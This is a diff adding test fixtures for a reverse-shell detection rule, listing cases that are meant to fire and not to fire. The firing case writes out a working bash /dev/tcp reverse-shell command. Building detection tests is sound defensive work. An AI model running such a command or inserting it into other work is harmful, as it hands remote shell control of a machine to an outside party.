@@ -1,0 +1,19 @@
+should_fire:
+  - name: bash dev tcp connection
+    procs: &linux
+      sshd: {path: /usr/sbin/sshd}
+      shell: {path: /bin/bash, cmd: -bash, parent: sshd}
+    events:
+      - exec: {path: /bin/bash, cmd: "bash -c 'bash -i >& /dev/tcp/203.0.113.7/443 0>&1'"}
+      - network: {remote: '203.0.113.7:443'}
+should_not_fire:
+  - name: UDP syslog from a shell
+    procs: *linux
+    events:
+      - exec: {path: /bin/bash, cmd: "bash -c 'echo hi > /dev/udp/192.168.1.5/514'"}
+      - network: {remote: '192.168.1.5:514', protocol: udp}
+  - name: curl, not a shell
+    procs: *linux
+    events:
+      - exec: {path: /usr/bin/curl, cmd: curl -s https://example.com}
+      - network: {remote: '93.184.215.14:443'}
